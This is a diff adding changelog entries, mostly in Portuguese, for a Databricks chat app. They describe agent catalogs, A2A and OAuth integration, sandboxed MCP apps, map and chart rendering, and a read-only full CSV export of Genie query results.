+  service principal do app"), a diferença para a última versão aprovada vista na sessão, aprovar, rejeitar (com
+  motivo), revogar e a configuração de agentes. Todo erro é mostrado por código, pelos catálogos de idioma, nunca pelo
+  texto do servidor.
+- **`GET /api/agents/tool-options`** (somente leitura, dono). Lista os tipos de ferramenta admitidos (com a política da organização
+  aplicada, pelas mesmas regras de admissão da execução) e só os serviços do catálogo de classe `databricks`. Falha de leitura do
+  catálogo ou da política responde 500 `internal_error`, sem lista parcial.
+- **`POST /api/agents/schedule-preview`** (somente leitura). Devolve a descrição de um agendamento e suas próximas três
+  ocorrências, calculadas pelas mesmas funções do agendador. O navegador só formata esses instantes no fuso escolhido
+  (padrão: o do navegador) e não faz conta de agendamento nem de fuso. Mesmas guardas das demais rotas de agentes
+  (404 `agents_disabled` com a funcionalidade desligada, autenticação, CSRF, limite de corpo); não lê nem grava linhas.
+- **MCP Apps: interfaces interativas das tools MCP dentro do chat.** Quando uma tool MCP que o modelo chamou declara um
+  recurso de interface (`_meta.ui.resourceUri`), o chat mostra, sob a resposta, o botão "Abrir app" com os domínios que
+  o app pode contatar. Abrir carrega a interface da própria tool em um quadro isolado (`sandbox="allow-scripts
+  allow-forms"`, origem opaca) servido por `GET /api/mcp-apps/view/:toolCallId` com uma CSP própria no cabeçalho, feita
+  só com os domínios que o servidor declarou: o app não alcança a página, os cookies nem a API deste aplicativo. As
+  chamadas de tool que o app faz passam pelas mesmas regras de uma chamada do modelo (classe de credencial, política de
+  tools da organização, serviço oculto, token de quem pediu) e pedem confirmação com os argumentos completos; "mensagem"
+  do app só preenche o compositor, sem enviar. No máximo 4 apps por resposta, 3 abertos por página, recurso de até
+  1 MiB; uma tool só para app nunca é oferecida ao modelo. Migração `0016_tool_call_ui_resource` (coluna
+  `chat_tool_calls.ui_resource`). A funcionalidade vem **desligada**: o administrador a liga em Configurações → Tools
+  e o operador pode forçá-la desligada com `MCP_APPS_DISABLED=1`. Nova dependência de cliente
+  `@modelcontextprotocol/ext-apps` fixada em `1.7.5` (ADR 0019). A verificação no gateway real ainda não foi feita.
+  Uma política de CSP com mais de 4096 caracteres é recusada na captura (o resultado simples da tool permanece, código
+  `csp_too_long`), nunca encurtada; e os erros das chamadas de tool de um app são registrados só como código.
+- Database layer for Studio agents: private by default, shared with named users or groups as editor or run-only, immutable published versions, per-runner run history, and admin-approved sharing with every workspace or account user (migrations 0043 and 0044).
+- **Cliente A2A: agentes externos no catálogo e no chat (agentes, T10).** Um administrador cadastra um agente A2A 1.0 pela URL do
+  cartão em Configurações → Agentes (`/api/admin/agent-catalog`: cadastrar, verificar, ligar e desligar, remover; tudo auditado como
+  `agent_catalog.*`). O cartão é lido **sem nenhuma credencial**, só do próprio host e sem seguir redirecionamentos; o cadastro
+  nasce desligado. O agente liga-se ao chat como uma ferramenta `agent`: resposta em streaming (SSE) ou `SendMessage` com consulta
+  da tarefa, `CancelTask` ao parar, e o `contextId` da conversa guardado por chat e agente. O token do Databricks só vai a hosts deste workspace; um agente em outro host usa uma credencial do app: o cadastro guarda só a
+  referência de um segredo do Unity Catalog (`catalogo.esquema.segredo`), que o service principal do app lê na hora da chamada
+  (cache curto em memória, `A2A_SECRET_TTL_MS`, padrão 5 minutos; nunca gravado nem exibido). O acesso se controla no Unity
+  Catalog: o cartão mostra o `GRANT` a executar quando o app não consegue ler o segredo. O agente mostra o selo "Executa como o
+  app". O cartão de administração fica em Configurações → Ferramentas, independente do recurso de agentes agendados. O texto devolvido é limitado a 20.000 caracteres e marcado como
+  externo e não confiável; os logs trazem só um código. Textos em português, inglês e espanhol.
+- **Login por usuário em agentes A2A (`oauth2-user`, agentes, T11).** Um agente A2A pode usar a conta de cada pessoa em vez de uma
+  credencial do app. O administrador cadastra o provedor de login em Configurações → Agentes → Provedores de login (OAuth)
+  (`/api/admin/a2a-oauth-providers`, auditado como `a2a_oauth_provider.upsert` e `.delete`): endereços de autorização e de token, ID do
+  cliente, escopos e os endereços que podem receber o token (`hostPatterns`). Um segredo do cliente, se o provedor exigir, é só uma
+  referência do Unity Catalog (`catalogo.esquema.segredo`); o valor nunca é digitado, gravado nem devolvido. O cadastro do agente
+  exige um provedor que exista e cujos endereços incluam o do próprio agente.
+- **Cartão "Autorizar" no chat e "Minhas conexões" nas configurações.** Quando o agente responde `auth_required`, a mensagem mostra um
+  cartão com o provedor e o motivo; Autorizar abre o provedor em outra janela e, ao voltar, "Tentar novamente" refaz o turno pelo mesmo
+  caminho do Retry. Em Configurações → MCP, "Minhas conexões" lista cada provedor, mostra se a pessoa está conectada e permite
+  Conectar, Reconectar e Desconectar (apaga os tokens dela). Textos em português, inglês e espanhol.
+- A chave que cifra os tokens (`A2A_TOKEN_ENC_KEY`, 32 bytes em base64) vem de um segredo do app; veja
+  `bundle/optional/a2a-token-key-secret.yml.example` e o bloco novo em `app.yaml`. O endereço de retorno do provedor é o
+  `DATABRICKS_APP_URL` do app (ou `A2A_OAUTH_REDIRECT_BASE`), e aparece na tela do administrador para ser cadastrado no provedor.
+- **Documentação dos agentes e ADRs 0020 a 0025 (agentes, T13).** `docs/agents.md` (e as versões em português e espanhol)
+  foi reescrita para o que foi entregue: o catálogo unificado com as três origens (Studio, A2A e Unity Gateway) e o selo de
+  origem, o Agent Studio (versões imutáveis, painel de execução, nós de aprovação), o compartilhamento por papel e por
+  pedido aprovado por um administrador (sem autoaprovação), os agentes A2A com as três estratégias de credencial
+  (`databricks-obo`, `oauth2-user`, `app-credential`) e os passos de configuração, incluindo o `GRANT` do segredo no Unity
+  Catalog, os agentes do Unity Gateway e a mudança dos agentes agendados para `#/schedules`. Os ADRs registram o catálogo
+  único, os grafos versionados compartilhados por papel, as execuções que agem como quem as inicia, as credenciais A2A (D112 e
+  as regras de renovação do `oauth2-user`), os agentes Unity e o relógio único da execução. O `CONTRIBUTORS.md` credita as
+  ideias de jcsn13.
+- Database layer for the Agents tab catalog: an admin-curated catalog of A2A and Unity Gateway agents (everyone reads, an admin writes, new entries start off), each user's per-agent access state, the A2A conversation ids of a chat, and per-user OAuth tokens for agents that need them (migration 0045).
+- The runtime behind Studio agents: the graph schema and node catalog (trigger, llm, agent, if, merge, approval and two outputs), `validateGraph` per trigger, and `runGraph` with step, time, concurrency and output caps. The agent node runs the chat tool loop with the invoker's own token and policy, never offers another agent (depth 1) and withholds outward sends until an approval node is approved. Run time is metered by one clock: node and run time limits count active time only, time spent waiting for an approval has its own budget (300 s) and count (20), and the caller's wall limit is never paused. No routes or screens use it yet.
+- **Rotas do Agent Studio, fila de aprovação de compartilhamentos amplos e sino de notificações (agentes, T4).** Novas rotas
+  `/api/studio-agents/*` (criar, editar, versões, publicar, duplicar, membros, pedidos de compartilhamento com o workspace ou a
+  conta), `/api/studio-agent-runs/*` e a execução em SSE (`run.start`, `step.start`, `step.end`, `token`, `awaiting_approval`,
+  `run.end`), com aprovação e cancelamento só pelo próprio executor. A fila de aprovação fica em
+  `/api/admin/agent-share-requests/*` (aprovar com o hash revisado, rejeitar e revogar com motivo, auditado; o dono não aprova o
+  próprio pedido) e as notificações em `/api/notifications`. Quem não tem acesso a um agente recebe o mesmo 404 de um id que não
+  existe. Cada execução usa a identidade e o token de quem executa, relógio monotônico e o teto de tempo das configurações; os
+  gastos entram no taxímetro como `studio_agent`. Os avisos de fim de execução (`approval_timeout`, `approval_cap`,
+  `run_deadline`, entre outros) saem em português, inglês e espanhol. Os interruptores `agent_studio_enabled` e
+  `agent_broad_share_enabled` desligam as rotas (404 `agents_disabled`).
+- **Descompartilhar um agente do Studio aprovado**: o criador encerra sozinho o compartilhamento
+  amplo (workspace ou conta) que um admin aprovou, com `DELETE /api/studio-agents/:id/broad-share-requests/:rid`
+  (antes respondia 409 `not_pending`). O pedido vai para `withdrawn`, o acesso termina na hora,
+  a auditoria `agent.share.unshare` é gravada pelo banco na mesma transação e ninguém é notificado.
+  Pedidos rejeitados, retirados ou revogados continuam 409.
+- **Tempos por etapa guardados na execução**: `studio_agent_runs.steps` passa a guardar `activeMs`
+  e `waitMs` de cada etapa (inteiros não negativos), além de `node`, `status`, `ms` e `code`.
+- **Agentes como ferramentas do chat**: o chat chama um agente do Studio por tool call ou por `@`. `@` no
+  campo de mensagem lista os agentes que a pessoa pode executar e insere um chip (estado, não texto); o
+  servidor oferece ao modelo, só naquele turno, a ferramenta de cada agente mencionado (até 8 por turno,
+  mencionados primeiro). A mesma ferramenta é oferecida nos três caminhos do turno (chat, continuar e
+  regenerar) e na execução sem supervisão.
+- `GET /api/agent-catalog` (`?source=`, `?q=`) devolve os cartões dos agentes executáveis pelo chamador,
+  escopados no app pelo dono e pelos compartilhamentos; `server/agents/sources.ts` é o encaixe das fontes
+  (Studio agora; Unity e A2A plugam o mesmo adaptador).
+- A chamada roda o agente com a identidade de quem chamou, o relógio monotônico e o tempo que resta do
+  turno (`wallBudgetMs`); o resultado volta marcado como dado não confiável, limitado a 60.000 caracteres,
+  e o uso é registrado como `studio_agent` só durante a chamada. Dentro de uma execução de agente o
+  grupo `agents` nunca é oferecido (profundidade 1). Um pedido de aprovação dentro da chamada é recusado.
+- Política da organização: o grupo `agents` (e `agents.studio`, `agents.a2a`, `agents.unity`) liga e
+  desliga os agentes como ferramentas; novo cartão em Configurações → Administração → Ferramentas.
+- `tool_choice`: com uma única menção, o turno força a ferramenta na primeira rodada se o modelo tem a flag
+  `toolChoice` no catálogo; sem a flag, uma diretiva de sistema pede o uso da ferramenta.
+- Seção **Agentes** no seletor de ferramentas (desligados por padrão) e textos em pt, en e es.
+
+- Interruptor global `agents_catalog_enabled`: desligado, `GET /api/agent-catalog` responde `404 agents_disabled` e o registro de fontes não lista, não resolve e não executa agentes (inclusive referências antigas `agent:<key>` de um turno iniciado antes da troca), nos três caminhos do turno e na execução sem supervisão.
+- O interruptor `agents_catalog_enabled` falha fechado: se a leitura da configuração falhar, o catálogo e as ferramentas de agente ficam desligados (mesma resposta `agents_disabled`), e os logs do código de agentes registram só um código de erro e ids, nunca o texto da exceção.
+- **Aba Agentes** (`#/agents`): uma lista só com os agentes que a pessoa pode usar, de qualquer origem. O selo de
+  origem (Studio, A2A, Unity Gateway) é a única diferença entre eles. Filtros Todos, Meus, Compartilhados
+  comigo, Unity Gateway e A2A, busca por nome ou descrição e um painel de detalhes com "Usar no chat", que abre
+  um chat novo com o chip `@` do agente já no campo de mensagem. Unity Gateway e A2A mostram um estado vazio
+  claro enquanto não houver agentes dessas origens; uma origem que não respondeu é dita, sem esconder as outras.
+  Quando o administrador desliga os agentes, a aba diz isso. Textos em português, inglês e espanhol.
+- "Criar agente" abre a entrada do Agent Studio (`#/agents/new`), que por ora avisa que o Studio ainda não está
+  disponível nesta versão.
+- **Agent Studio** (`#/agents/studio/:id`): o editor visual de agentes. Paleta de nós (gatilho, modelo, agente com
+  ferramentas, condição, unir, aprovação, resposta e artefato), canvas com conexões, e um inspetor gerado a partir
+  do catálogo de nós do servidor. Os erros de validação aparecem no próprio nó, em vermelho e com texto. Dá para
+  executar o agente vendo cada passo ao vivo (com o tempo trabalhando e o tempo aguardando), responder ao pedido de
+  aprovação, salvar o rascunho, publicar versões e carregar uma versão antiga como rascunho. Se outra pessoa salvou
+  antes, o Studio oferece "Recarregar e reaplicar", que traz a versão dela e põe as suas mudanças por cima. A paleta
+  e o inspetor funcionam só com o teclado (inclusive para conectar nós) e há um tour guiado, que pode ser pulado e
+  refeito pelo botão "Tour". Textos em português, inglês e espanhol; o Studio é carregado em um bloco próprio.
+- "Criar agente" agora pede o nome e abre o Studio do agente novo; o painel de detalhes de um agente do Studio
+  ganha "Editar no Studio" para quem é dono ou editor.
+- **Compartilhamento de agentes no Studio.** Quem criou o agente o compartilha com pessoas e grupos como editor ou usuário, pede o compartilhamento com todo o workspace ou toda a conta (um administrador aprova ou rejeita com motivo) e pode retirar o pedido ou parar de compartilhar o que já foi aprovado. Um membro usuário lê a versão publicada e a duplica.
+- **Fila de compartilhamentos amplos em Configurações → Admin → Agentes**, com os conectores e a definição somente leitura da versão; aprovar envia o hash da versão revisada. O sino na barra lateral avisa quem criou o agente da decisão, com o motivo e o nome do agente.
+- `PUT /api/studio-agents/:id/members` aponta cada linha recusada (`errors: [{ index, kind, principal, code }]`), e o diálogo marca a linha; o que a pessoa altera enquanto o salvamento está em andamento não é mais sobrescrito pela resposta.
+- **Agentes do Databricks (Model Serving) entram no catálogo de agentes.** Os endpoints de agente que o próprio usuário
+  enxerga aparecem como cartões e podem ser chamados no chat com `@`, sempre com a identidade dele (a permissão
+  CAN QUERY do Databricks vale; o app nunca usa a própria credencial). Sem permissão, o cartão some por 10 minutos só
+  para aquele usuário. Os Agent Services do Unity Catalog ainda não aparecem: o Databricks não oferece como chamá-los.
+  O administrador pode desligar a fonte com `agents.unity` na política de ferramentas.
+- **Roteador de intenção com o OpenJev (Qwen3.5 4B), atrás de `INTENT_ROUTER`.** O classificador de intenção
+  do turno (deck, documento, planilha, imagem, dados da empresa) agora pode consultar o OpenJev no System One:
+  uma única requisição em lote por turno, com uma pergunta de sim/não por rota e por ferramenta habilitada
+  (cerca de 0,3 s e US$ 0,04 por 1.000 turnos). Regras sobre as probabilidades e o sinal dos regex decidem
+  quando o modelo está confiante. `INTENT_ROUTER=race` (padrão: os dois saem juntos; o OpenJev decide quando confiante e o Haiku é abortado,
+  senão o Haiku decide; se os dois falham, decidem os regex), `shadow` (o Haiku decide; o OpenJev roda em
+  paralelo, sem ser aguardado, e só alimenta a telemetria) e `haiku` (só o classificador de antes: a reversão).
+  No re-score offline de 40 itens novos, o race acertou 40/40, igual ao Haiku, com 7/7 de recall de deck nos
+  pedidos multi-rota. O roteador nunca remove uma ferramenta habilitada nem a busca na web: o veredito sobre
+  elas é só dica e telemetria. `INTENT_OPENJEV_ENDPOINT` troca o modelo (padrão `system.ai.openjev-qwen35-4b`);
+  vazio, ou um workspace sem o endpoint (404), volta ao Haiku com uma linha de log. Cada chamada vira uma linha
+  `intent_openjev` no taxímetro (entrada US$ 0,042 por 1M de tokens, saída 0), o modelo não entra no seletor e o
+  evento `intent_router` leva só decisões e probabilidades, nunca o texto da mensagem. Operações §6.18 (EN,
+  pt-BR, es).
+- **Geometria dos mapas, offline e no próprio app.** Países (Natural Earth 1:110m, domínio público), os 27 estados e os
+  5.570 municípios (IBGE, CC BY 4.0) são simplificados e projetados na hora de gerar (`node scripts/geo/build-geo.mjs`) e
+  ficam versionados em `shared/geo/data` (arquivos com hash no nome, `manifest.json` e `NOTICE` com licença e atribuição
+  «Fonte: IBGE»). O mundo usa Equal Earth e o Brasil usa uma cônica de áreas iguais, então a área colorida de um mapa
+  coroplético continua honesta. Reexecutar o script com as mesmas fontes gera os mesmos bytes.
+- **`GET /api/geo/:file`** serve esses arquivos no mesmo domínio (sem tiles nem CDN): só nomes listados no manifesto
+  respondem, tudo o mais é 404; os arquivos com hash saem com `Cache-Control: public, immutable`.
+- **Mapas no servidor: casamento de regiões, layout e SVG.** `matchGeo` (`shared/geo/match.ts`) lê uma coluna de rótulos como
+  países (ISO 2/3 e nomes em pt, en e es), estados (sigla, `BR-SP`, nome, código IBGE) ou municípios (código de 7 dígitos,
+  «Nome - UF», «Nome/UF», «Nome (UF)»; um nome solto que existe em vários municípios nunca é adivinhado) e exige 80% de acerto.
+  `layoutMap` e `mapToSvg` (`shared/geo/layout.ts`) pintam o coroplético (5 classes por quantis, divergente quando cruza zero,
+  «sem dados») e o mapa de pontos (raio em raiz quadrada, cor por grupo só até 3 grupos) com cores já resolvidas: o SVG não
+  tem `var(`, nem referência externa.
+- **Candidatos de gráfico trazem um descritor `geo`.** Uma tabela por UF, estado ou país (ou com colunas lat/lng) ganha
+  `geo` no candidato (camada, arquivo, casadas/total e as linhas já com a chave); o tipo do gráfico continua sendo escolha do
+  modelo, e o texto dos candidatos só avisa que um mapa é possível. Uma tabela de 27 UFs, uma linha por UF, agora vira candidato.
+- **Planilha com coroplético.** Um gráfico `choropleth` numa aba vira uma escala de cor nativa sobre a coluna de valores, uma
+  coluna «Chave geográfica» ao lado da tabela e a nota de atribuição (Natural Earth · IBGE). Se a coluna não é geografia, fica
+  só a tabela.
+- **Mapas coroplético e por coordenadas no chat.** Quando o modelo escolhe `choropleth` ou `pointmap`, o bloco de
+  gráfico desenha o mapa em SVG a partir da geometria de `/api/geo` (buscada sob demanda, com esqueleto até chegar,
+  sem nenhuma requisição externa): UFs e países por região, ou pontos por latitude e longitude sobre o Brasil ou o
+  mundo. Dois rótulos que apontam para a mesma região mantêm o primeiro e nunca são somados; o que não encontra região
+  aparece na contagem "sem correspondência". Tem dica ao passar o mouse, legenda, atribuição "Natural Earth · IBGE",
+  paletas separadas para claro e escuro, exportação em PNG e a visão em tabela como caminho de teclado e leitor de
+  tela (o texto alternativo cita a maior e a menor região). A política de gráficos e o guia do modelo passaram a
+  citar os dois tipos; o servidor nunca troca o tipo escolhido. O preview de planilha também desenha o mapa de um
+  gráfico `choropleth`. Ideia de jcsn13 (#181).
+- **Mapas coropléticos e de pontos nos slides.** Uma figura `data-prism-chart` do tipo `choropleth` ou `pointmap` agora é
+  desenhada no preview, no editor e na exportação com o mesmo layout do mapa do chat e as cores do design system do deck.
+  A geometria (embutida, sem tiles nem CDN) carrega depois da primeira pintura: até lá a figura fica como o espaço reservado
+  salvo, e um mapa cujos rótulos não casam com as regiões vira tabela. O slide salvo guarda só o atributo, nunca geometria.
+- **No .pptx o mapa é uma imagem PNG**, como os demais gráficos (sem formas nativas). A exportação espera a geometria
+  carregar antes de rasterizar, então nunca sai uma figura vazia. O modelo de geração de slides agora conhece os dois tipos de mapa.
+- **Miniaturas de pré-visualização dos artefatos**: os cards da aba Artefatos, os cards de planilha e
+  documento no chat e cada linha do painel de versões mostram a miniatura 16:9 do artefato
+  (`ArtifactThumbnail`, `<img>` preguiçoso vindo de `thumbnailUrl`). Sem URL (`ARTIFACT_THUMBNAILS=off`),
+  em erro ou em 204, o card mantém o ícone do tipo, sem deslocar o layout. Nenhuma tela de admin as exibe.
+- **Especificação de gráfico v2 (`shared/chartSpec.ts`), sem mudança visível ainda.** O modelo passa a escolher o tipo do gráfico e
+  o formato (eixos, rótulos, destaque, anotações, legenda, ordem); este PR entrega só a base pura que valida e deriva essa escolha:
+  21 tipos (`bar`, `line`, `area`, `combo`, `scatter`, `bubble`, `histogram`, `box`, `heatmap`, `treemap`, `waterfall`, `funnel`,
+  `sankey`, `pie`, `donut`, `kpi`, `bullet`, `slope`, `dumbbell`, `choropleth`, `pointmap`) e o objeto `format`.
+- **`validateChartSpec` só remove o que não dá para desenhar e nunca troca a escolha do modelo.** Um erro fatal (tipo desconhecido,
+  forma errada, pizza com valor negativo, ciclo no sankey, spec acima de 48 KB) vira tabela com nota; o resto é reparado e vira um
+  código de problema. Os problemas trazem só o código e um caminho estrutural, nunca rótulo nem valor.
+- **`chartDerive`** calcula o que o modelo não deve calcular (faixas de histograma, quartis de Tukey do boxplot, degraus da
+  cascata, média e mediana de linhas de referência, pilha em 100%, ordenação) e **`chartSpecUpgrade`** converte os blocos v1
+  (`chartType` + `series`) de e para o v2, com identidade para os 8 tipos antigos. `chartProfile.classifyLabels` (do #253) descreve
+  os rótulos (temporal, ordinal ou categórico) como fato para o modelo, e `chartDataSignature` passa a incluir o tipo.
+- **O validador não coage nem engole.** Um número escrito como texto (`"4"`) é do tipo errado: vira problema `unknown_key` e o ponto
+  sai (nunca é convertido). Chaves desconhecidas dentro de séries, pontos, nós, ligações e itens também viram problema. Os tetos de
+  256 KB (entrada) e 48 KB (spec final) contam bytes UTF-8, não unidades UTF-16.
+- **Os gráficos do chat passam a ser desenhados com ECharts** a partir do spec v2 que o modelo escolheu: os 19 tipos que não são mapas (barras, linhas, área, combo, dispersão, bolhas, histograma, boxplot, mapa de calor, treemap, cascata, funil, sankey, pizza, rosca, indicador, bullet, inclinação e haltere), com eixos, rótulos de dados, destaque, anotações, legenda, ordenação e orientação como o modelo definiu. O renderizador nunca troca o tipo. Dica de ferramenta, alternar série pela legenda, destaque ao passar o mouse, zoom, Gráfico/Tabela, PNG, CSV e "Redefinir zoom" funcionam em todos. Textos do modelo são sempre texto: tooltips e rótulos usam formatadores nossos que escapam HTML (`shared/chart/*`).
+- **Exportar os dados do gráfico em CSV** (`Exportar dados (CSV)`), com células de texto que parecem fórmula neutralizadas.
+- **`CHART_ENGINE`**: `legacy` mantém o caminho Recharts para os 8 tipos v1 (chave `prism.chartEngine` no `localStorage` ou `VITE_CHART_ENGINE` no build); qualquer outro tipo vira tabela.
+- **`scripts/check-chart-chunks.mjs`** (`npm run check:chart-chunks`): lê o manifest do build e falha se algum chunk de gráfico passar de 250 KB gzip ou se o bundle inicial crescer.
+- **O modelo escolhe o gráfico e o servidor o entrega como está (CH3).** O bloco `chart` agora é a especificação v2
+  (`{"type":"chart","v":2,"spec":{type,data,format}}`), validada nos dois modos (referência a um candidato ou dados em
+  linha) e também nos blocos v1, que continuam aceitos. O tipo e o `format` que o modelo escolheu (eixos, rótulos de
+  dados, destaque, anotações, legenda, ordem) chegam ao renderizador sem troca nem reordenação; só o que não pode ser
+  desenhado é removido, e um gráfico que não pode ser desenhado vira uma tabela com o rodapé discreto. Cada gráfico
+  guardado carrega `chartId` (`c:<mensagem>:<n>`), base da edição de formato por tool (CH4).
+- **Guia de gráficos sob demanda.** O núcleo da política de gráficos ficou curto (cerca de 770 tokens) e a referência
+  completa (quando cada tipo serve, todos os controles de formato, o método de storytelling e seis exemplos) só entra
+  em turnos de gráfico ou de dados (`detectCapabilities` ganhou `chart`). `CHART_SPEC=v1` restaura o texto antigo e
+  grava blocos v1.
+- **Observabilidade dos gráficos:** uma linha `chart_spec` por gráfico (tipo, modo, fatal, códigos de problema e
+  recursos de formato usados) e os contadores `chart_duplicate_dropped` e `chart_same_data_forms`, sem nenhum rótulo
+  ou valor.
+- **O modelo reformata um gráfico que já fez, sem reenviar os dados (`update_chart`).** Em outro turno, pedir "destaque o Sul",
+  "tire os rótulos" ou "troque para linhas" muda só o tipo e o formato: eixos, rótulos, legenda, destaque, anotações, números,
+  cores e título. O formato vai como um patch de mesclagem (um valor novo substitui, `null` remove, uma lista substitui inteira),
+  e os dados continuam exatamente os mesmos. Uma chave `data` é recusada com `unknown_key`, um tipo que não cabe nos dados volta
+  com a lista `compatible_types`, e o resultado é um gráfico novo logo abaixo do original (`derivedFrom`), que continua na
+  conversa. A ferramenta só aparece quando o chat já tem um gráfico, e vale nas três rotas de turno (chat, continuar e regenerar).
+- **Isolamento do `update_chart`:** a mensagem de outra pessoa, outra conversa da mesma pessoa, uma mensagem apagada, um gráfico
+  que virou tabela e um id malformado dão a mesma resposta "não encontrado".
+- **Gráficos nos slides: o modelo escolhe o tipo e o formato, e o slide guarda só o dado.** No deck HTML o modelo escreve uma figura
+  `data-prism-chart` com o mesmo spec v2 do chat (qualquer tipo, mais título com a conclusão, eixos, rótulos, destaque, anotações e
+  legenda) em vez de desenhar SVG à mão. O servidor valida o spec pelo mesmo caminho do chat e grava só o atributo canônico; um spec
+  que não pode ser desenhado vira uma tabela com os dados. Na pré-visualização, no editor e no documento da exportação o gráfico é
+  desenhado com as cores, a tinta e a fonte do design system selecionado (nada é ajustado a um DS específico: a leitura é por papel do
+  token, e uma cor de alta/baixa que some no fundo do DS é aproximada da tinta). O editor tira o desenho ao salvar. Decks antigos com
+  SVG desenhado à mão não mudam.
+- **`update_chart` também edita o gráfico de um slide** (`d:<deck>:<slide>:<n>`): só o atributo daquela figura é reescrito, os dados
+  ficam idênticos e o deck vira a versão seguinte pelo mesmo caminho do `update_deck`. Com o deck sendo gerado ou revisado a resposta
+  é 409 com a fase, antes de ler qualquer coisa; deck de outro chat, de outra pessoa, apagado ou id malformado dão o mesmo
+  "não encontrado".
+- **Gráficos de planilha viram gráficos nativos do Excel com o formato que o modelo escolheu.** O tipo (barra, linha, área, combo,
+  dispersão, bolhas, histograma, cascata, pizza, rosca, slope) e o formato (título, eixos com escala log e formato de número, segundo
+  eixo, rótulos por ponto, destaque de um ponto ou série, empilhamento 100%, ordenação, legenda, linhas de meta) agora saem no
+  `.xlsx` como partes de gráfico editáveis (`c:dPt`, `c:dLbl`, `c:logBase`, `c:numFmt`), com as cores, a tinta e a fonte do design
+  system selecionado. Uma ordenação sobre uma tabela fora de ordem plota de um intervalo oculto `_prism_charts` (cópias vivas das
+  células, a tabela não muda); linhas de meta e cascatas usam o mesmo intervalo. Anotações que o Excel não desenha (notas, faixas)
+  viram uma legenda de uma linha abaixo do gráfico. Tipos que o Excel não desenha (box, treemap, funil, sankey, bullet, dumbbell, KPI,
+  mapa de pontos) continuam como a tabela, com uma nota; o servidor nunca troca o tipo. Planilhas e gráficos v1 saem byte a byte como antes.
+- **`update_chart` também edita o gráfico de uma planilha** (`s:<planilha>:<aba>:<n>`): só o tipo e o formato daquele gráfico mudam,
+  a tabela (os dados) fica idêntica e a planilha vira a versão seguinte pelo mesmo caminho do `update_spreadsheet`, com o mesmo
+  isolamento (409 com a planilha em edição; de outro chat, de outra pessoa, apagada ou id malformado dão o mesmo "não encontrado").
+- **Gráficos que o Excel não desenha ganham uma imagem na planilha.** Box, treemap, funil, sankey, bullet e dumbbell (e uma cascata que
+  cruza o zero) saem no `.xlsx` com a tabela e um PNG do gráfico ao lado, desenhado no servidor a partir do mesmo SVG do deck
+  (`@resvg/resvg-wasm`, sem addon nativo, sem navegador). O texto usa a fonte IBM Plex Sans embutida (licença OFL, `shared/chart/fonts/NOTICE`)
+  e as cores são as do design system selecionado. O título fica na célula acima da imagem e uma nota abaixo diz que é uma imagem estática.
+  Se a imagem passar do limite de tamanho (1,5 MB) ou o rasterizador não estiver disponível, a planilha mantém a tabela com a nota de antes.
+  O build copia o `.wasm` para `server-dist/resvg_bg.wasm`; o bundle de rollback (`legacy.cjs`) não leva o rasterizador e continua com a tabela e a nota.
+- **A tabela de uma planilha alimenta cada tipo do jeito que ele pede.** Funil lê a primeira coluna de valor; treemap, os valores positivos; bullet, valor e meta
+  (a segunda coluna); box agrupa as linhas por categoria que se repete (ou uma caixa por coluna); sankey lê origem, destino (coluna de texto) e valor, ou uma
+  matriz de fluxos (linhas são origens, colunas são destinos).
+- **Servidor do "Baixar resultado completo (CSV)" de respostas da Genie One.** A Genie devolve ao app só 50 linhas de amostra
+  (5.000 no máximo, no bloco interno dela), então o CSV de uma tabela do chat nunca trazia o resultado inteiro. Agora o
+  servidor guarda, junto da chamada de ferramenta, o SQL que a Genie executou (`chat_tool_calls.result_refs`, migração 0035; o
+  SQL nunca vai ao navegador) e, sob demanda, executa esse SQL de novo com o token **de quem baixa** (Statement Execution,
+  `EXTERNAL_LINKS` + CSV), de modo que filtros de linha e máscaras do Unity Catalog valem como na Genie. O arquivo é
+  transmitido por streaming, sem ficar na memória: BOM único, cabeçalho único, proteção contra fórmulas (`=`, `+`, `-`, `@`)
+  só em colunas de texto, teto de 1 GiB (`GENIE_EXPORT_MAX_BYTES` só pode baixar o teto), cancelamento do statement quando o
+  navegador desconecta ou passam 10 minutos. Pode exportar o dono do chat e, em chat de projeto, qualquer membro do projeto,
+  cada um com a própria identidade; quem recebeu um compartilhamento ao vivo não exporta. Rotas: `POST
+  /api/sessions/:id/messages/:messageId/tool-calls/:callId/full-export`, `GET|DELETE /api/full-exports/:exportId` e `GET
+  /api/full-exports/:exportId/file`. O recurso sai **desligado**: só `GENIE_FULL_EXPORT=on` o liga (qualquer outro valor, ou ausente, deixa as quatro rotas em 404 e tira `exportRefs` do payload das mensagens, então a interface não mostra nada). O botão na interface vem na tarefa seguinte.
+- **Somente leitura garantido pelo Databricks, não pelo nosso parser.** O SQL guardado vem de um modelo e um `SELECT` pode ter efeito
+  colateral (`SELECT create_file(...)` grava arquivos), e um analisador de texto não consegue provar o contrário. Por isso a execução
+  da exportação troca o token de quem baixa por um limitado a `sql:restricted-query` (`/oidc/v1/token`) e envia o statement só com ele:
+  o workspace recusa DML, DDL e acesso a volumes nessa sessão. Se a troca falhar, a rota responde `503 readonly_unavailable` e **nenhum**
+  statement é enviado (não há retorno ao token completo); a interface deve oferecer "Abrir na Genie". O token restrito faz uma única
+  requisição e não é guardado; status, blocos e cancelamento usam o token de quem baixa, porque o workspace os recusa ao token restrito.
+- **Só se exporta o que a Genie executou com sucesso.** Um item entra em `result_refs` apenas se `genie_get_query_result` disser
+  `ready` e `SUCCEEDED`, e o SQL é guardado byte a byte (se tiver NUL ou surrogate solto, que o `jsonb` não guarda, o item não é exportável).
+  A verificação de texto virou só de forma (`isSingleSelectStatement`): uma única consulta `SELECT`/`WITH ... SELECT`. A lista de palavras
+  proibidas saiu, e colunas chamadas `set`, `use`, `call` ou `copy` voltam a funcionar.
+- **Aviso de referências externas ao importar um kit de design system.** Ao importar um `.zip` ou pasta, o
+  Relatório da importação passa a listar, por host e tipo, o conteúdo externo que o kit mantém (`<link>` ou
+  `@import` do Google Fonts, fontes e imagens de CDN em `url()`, `<img src="https://…">`), explica que ele é
+  bloqueado para evitar vazamento de dados e orienta a colocar os arquivos dentro do `.zip`. O aviso não
+  bloqueia a importação e nada do que é guardado muda. O guia do usuário (en, pt-BR, es) ganhou a seção
+  correspondente. Os scripts locais dos cartões (arquivo ou inline) também entram: toda URL http(s) em literal de texto vira uma referência "outro", uma vez por host e arquivo (pode haver falso positivo; preferimos isso a perder um carregador). O inspetor de templates já importados não mostra a lista: o HTML guardado já perdeu os
+  `<link>` e `<script>` externos, então recalculá-la ficaria incompleta.
+- **Página de Observabilidade para admins (`#/observability`).** A aba Atividade mostra, para 7, 30 ou 90 dias, os totais, os
+  turnos por dia, os usuários (com detalhamento por usuário, que fica registrado na auditoria) e os recortes por tipo, modelo,
